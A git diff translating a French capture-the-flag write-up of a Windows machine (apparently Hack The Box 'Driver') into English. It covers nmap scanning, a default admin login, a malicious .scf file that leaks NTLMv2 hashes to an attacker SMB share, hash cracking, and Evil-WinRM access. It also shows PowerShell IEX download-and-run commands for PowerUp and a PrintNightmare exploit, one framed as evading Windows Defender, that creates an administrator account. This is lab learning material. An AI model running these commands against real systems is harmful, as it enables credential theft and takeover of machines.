@@ -34,19 +34,19 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (2354).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2355).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :** Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap :
+**Open Port Discovery with Nmap:** Exploring open ports and exporting in the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap --open -sS -n -Pn --min-rate 5000 -vvv 10.10.10.106 -oG allPorts
@@ -54,13 +54,13 @@ nmap --open -sS -n -Pn --min-rate 5000 -vvv 10.10.10.106 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (2356).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractport :**
+**Analysis of open ports with extractport:**
 
-Utilisation de la fonction extractport pour afficher de manière synthétique les ports ouverts et les copier dans le presse-papiers.
+Using the extractport function to in a concise format display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (2357).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap :** Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+**Scan version of ports with Nmap:** Using Nmap to scan version of ports and extract information in "targeted" file:
 
 ```bash
 nmap -sCV -p80,135,445 -oN targeted
@@ -68,35 +68,35 @@ nmap -sCV -p80,135,445 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (2358).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP:
+To resolve domain names to IP addresses via DNS, the domain name associated with its IP address is inserted into the `/etc/hosts` file:
 
 <figure><img src="../../../.gitbook/assets/image (2360).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### Analyse du port 80 :
+### Analysis of Port 80:
 
-Le port 80 héberge un serveur web avec un panneau de connexion.
+Port 80 hosts a web server with a connection panel.
 
 <figure><img src="../../../.gitbook/assets/image (2359).png" alt=""><figcaption></figcaption></figure>
 
-En analysant avec **WhatWeb**, on identifie un nom d’utilisateur par défaut : `admin`.
+Analyzing with **WhatWeb** identifies a default user name: `admin`.
 
 <figure><img src="../../../.gitbook/assets/image (2361).png" alt=""><figcaption></figcaption></figure>
 
-Tentative de connexion avec `admin:admin` comme identifiant.
+Attempt to connect to `admin:admin` as an identifier.
 
 ### MFP Firmware Upadate center:
 
 <figure><img src="../../../.gitbook/assets/image (2362).png" alt=""><figcaption></figcaption></figure>
 
-Le site propose une option de téléchargement de firmware. Le message indique :
+The site offers a firmware download option. The message indicates:
 
-> Sélectionnez le modèle d'imprimante et téléchargez la mise à jour du firmware correspondante sur notre partage de fichiers. Notre équipe de test examinera les téléchargements manuellement et commencera les tests prochainement.
+> Select the printer template and download the corresponding firmware update on our file sharing. Our testing team will review the downloads manually and start testing soon.
 
 <figure><img src="../../../.gitbook/assets/image (2363).png" alt=""><figcaption></figcaption></figure>
 
 ## Exploitation - SCF Malicious File :
 
-Création d'un fichier malveillant `.scf` pour capturer le NTLMv2 d’un utilisateur lorsqu’il l’ouvre :
+Creating a malicious `.scf` file to capture a user's NTLMv2 when it opens:
 
 ```
 [Shell]
@@ -106,7 +106,7 @@ IconFile=\\10.10.14.7\smbFolder\pentestlab.ico
 Command=ToggleDesktop
 ```
 
-Mise en écoute avec **impacket** pour capturer le NTLMv2 :
+Listening with **impacket** to capture NTLMv2:
 
 ```bash
 impacket-smbserver smbFolder $(pwd) -smb2support
@@ -126,9 +126,9 @@ john --wordlist=/usr/share/wordlists/rockyou.txt hash
 
 <figure><img src="../../../.gitbook/assets/image (2367).png" alt=""><figcaption></figcaption></figure>
 
-## Connexion SMB et WinRM:
+## SMB and WinRM connection:
 
-**Vérification des accès** avec CrackMapExec :
+**Access verification** with CrackMapExec:
 
 ```bash
 crackmapexec smb 10.10.10.106 -u 'tony' -p 'liltony'
@@ -136,7 +136,7 @@ crackmapexec smb 10.10.10.106 -u 'tony' -p 'liltony'
 
 <figure><img src="../../../.gitbook/assets/image (2368).png" alt=""><figcaption></figcaption></figure>
 
-**Connexion WinRM** avec CrackMapExec :
+** WinRM** connection with CrackMapExec:
 
 ```bash
 crackmapexec winrm 10.10.11.106 -u 'tony' -p 'liltony'
@@ -158,33 +158,33 @@ evil-winrm -i 10.10.11.106 -u 'tony' -p 'liltony'
 
 ## Privilege Escalation :
 
-### **1. Énumération avec PowerUp :**
+### **1. Enumeration with PowerUp:**
 
-* Téléchargement du script **PowerUp.ps1** sur la machine d’attaque et ajout de la commande `Invoke-AllChecks` à la fin pour lancer toutes les vérifications.
+* Downloading the **PowerUp.ps1** script on the attack machine and adding the `Invoke-AllChecks` command at the end to start all checks.
 
 {% embed url="https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/refs/heads/dev/Privesc/PowerUp.ps1" %}
 
-Transfert du script vers la machine victime via un serveur HTTP Python :
+Transferring script to the victim machine via Python HTTP server:
 
 ```bash
 python3 -m http.server 80
 ```
 
-Exécution sur la machine cible :
+Performance on target machine:
 
 ```powershell
 IEX(New-Object Net.WebClient).downloadString('http://10.10.14.7/PowerUp.ps1')
 ```
 
-> **Résultat** : Aucun élément pertinent trouvé.
+> **Result**: No relevant items found.
 
 <figure><img src="../../../.gitbook/assets/image (1179).png" alt=""><figcaption></figcaption></figure>
 
-### **2. Énumération avec winPEAS :**
+### **2. Enumeration with winPEAS:**
 
 {% embed url="https://github.com/peass-ng/PEASS-ng/releases/tag/20241101-6f46e855" %}
 
-Transfert de l’outil **winPEASx64.exe** vers la machine victime :
+Transfer of tool **winPEASx64.exe** to victim machine:
 
 `upload winPEASx64.exe`
 
@@ -194,11 +194,11 @@ Transfert de l’outil **winPEASx64.exe** vers la machine victime :
 
 ## **Exploitation de PrintNightmare \[CVE-2021-1675] :**
 
-Un processus **spoolsv** vulnérable est détecté, écoutant sur un port TCP.
+A vulnerable **spoolsv** process is detected, listening on a TCP port.
 
 <figure><img src="../../../.gitbook/assets/image (1182).png" alt=""><figcaption></figcaption></figure>
 
-Utilisation d'un script d'exploit pour PrintNightmare, disponible sur GitHub.
+Using an exploit script for PrintNightmare, available on GitHub.
 
 {% embed url="https://github.com/calebstewart/CVE-2021-1675" %}
 
@@ -206,13 +206,13 @@ Utilisation d'un script d'exploit pour PrintNightmare, disponible sur GitHub.
 
 voila les commandes a executter
 
-1. **Transfert du script** pour éviter le blocage par Windows Defender :
+1. **Transfer of script** to avoid blocking by Windows Defender:
 
 ```powershell
 IEX(New-Object Net.WebClient).downloadString('http://10.10.14.7/CVE-2021-1675.ps1')
 ```
 
-2. **Création d’un utilisateur administrateur** nommé `jordan` :
+2. **Establishment of an administrator user** named `jordan`:
 
 ```powershell
 Invoke-Nightmare -DriverName "Xerox" -NewUser "jordan" -NewPassword "jordan1234!$" 
@@ -222,13 +222,13 @@ Invoke-Nightmare -DriverName "Xerox" -NewUser "jordan" -NewPassword "jordan1234!
 
 `jordan:jordan1234!$`
 
-> **Statut** : L’utilisateur `jordan` est désormais dans le groupe administrateurs.
+> **Status**: `jordan` user is now in the admin group.
 
 <figure><img src="../../../.gitbook/assets/image (1187).png" alt=""><figcaption></figcaption></figure>
 
-### Connexion avec les Privilèges Administrateurs
+### Connection with Administrator Privileges
 
-Connexion à la machine via WinRM avec **Evil-WinRM** :
+Machine connection via WinRM with **Evil-WinRM**:
 
 ```powershell
 evil-winrm -i 10.10.11.106 -u 'jordan' -p 'jordan1234!$'
